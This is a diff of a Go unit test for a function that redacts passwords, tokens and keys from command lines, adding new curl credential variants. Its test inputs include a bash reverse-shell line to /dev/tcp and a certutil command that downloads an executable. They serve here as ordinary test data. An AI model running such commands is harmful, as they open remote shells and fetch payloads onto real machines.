@@ -297,7 +297,7 @@ func TestRedactCommandLine(t *testing.T) {
 	for _, line := range []string{
 		`app --password=S3CRET`, `app --password S3CRET`, `app --password "S3CRET S3CRET"`, `app /apikey:S3CRET`,
 		`curl -H "Authorization: Bearer S3CRET" https://x`, `curl -u bob:S3CRET https://x`, `git clone https://bob:S3CRET@host/r`,
-		`git clone https://bob:S3C/S3CRET@host/r`, `mysql -pS3CRET db`, `mysql -pSECRET db`, `sshpass -p SECRET ssh h`,
+		`curl -ubob:S3CRET https://x`, `curl -u"bob:S3CRET" https://x`, `git clone https://bob:S3C/S3CRET@host/r`, `mysql -pS3CRET db`, `mysql -pSECRET db`, `sshpass -p SECRET ssh h`,
 		`env AWS_SECRET_ACCESS_KEY=S3CRET app`, `app --db-token S3CRET`, `net user bob S3CRET /add`,
 		`app '{"client_secret":"S3CRET"}'`, `app S3CRETabcdefghijklmnopqrstuvwxyz`,
 		strings.Repeat("a ", 1000) + "--password=" + strings.Repeat("x", 100) + "S3CRET",
@@ -308,7 +308,7 @@ func TestRedactCommandLine(t *testing.T) {
 			t.Errorf("%q -> %q", line, got)
 		}
 	}
-	for _, line := range []string{`ssh -p 8080 host`, `powershell -path C:\a -nop`, `bash -i >& /dev/tcp/192.0.2.1/44 0>&1`} {
+	for _, line := range []string{`ssh -p 8080 host`, `powershell -path C:\a -nop`, `certutil.exe -urlcache -split -f http://a/a.exe`, `certutil -user -store`, `bash -i >& /dev/tcp/192.0.2.1/44 0>&1`} {
 		if got := core.RedactCommandLine(line); got != line {
 			t.Errorf("%q changed to %q", line, got)
 		}
